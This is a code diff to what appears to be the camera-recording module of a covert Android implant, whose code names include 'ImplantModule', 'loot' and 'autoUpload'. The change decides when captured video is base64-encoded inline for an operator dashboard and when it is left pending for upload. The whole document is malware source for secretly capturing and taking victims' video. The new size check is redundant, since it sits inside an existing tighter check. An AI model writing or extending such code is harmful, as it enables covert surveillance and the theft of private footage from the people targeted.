@@ -168,12 +168,19 @@ object CameraVideoModule : ImplantModule {
             .put("bytes", outputFile.length())
             .put("mime_type", "video/mp4")
             .put("filename", outputFile.name)
-            .put("pending", true)
+            .put("pending", outputFile.length() > 12L * 1024L * 1024L)
             .put("upload_started", autoUpload)
 
         if (includeBytes && outputFile.length() <= 3_000_000L) {
             try {
+                // Always attach inline for dashboard player when reasonably small
+            if (outputFile.length() <= 12L * 1024L * 1024L) {
                 result.put("video_b64", CryptoLayer.b64Encode(outputFile.readBytes()))
+                result.put("pending", false)
+            } else {
+                result.put("pending", true)
+                result.put("hint", "Video is large; fetch via loot when upload completes.")
+            }
             } catch (_: Exception) {
             }
         }
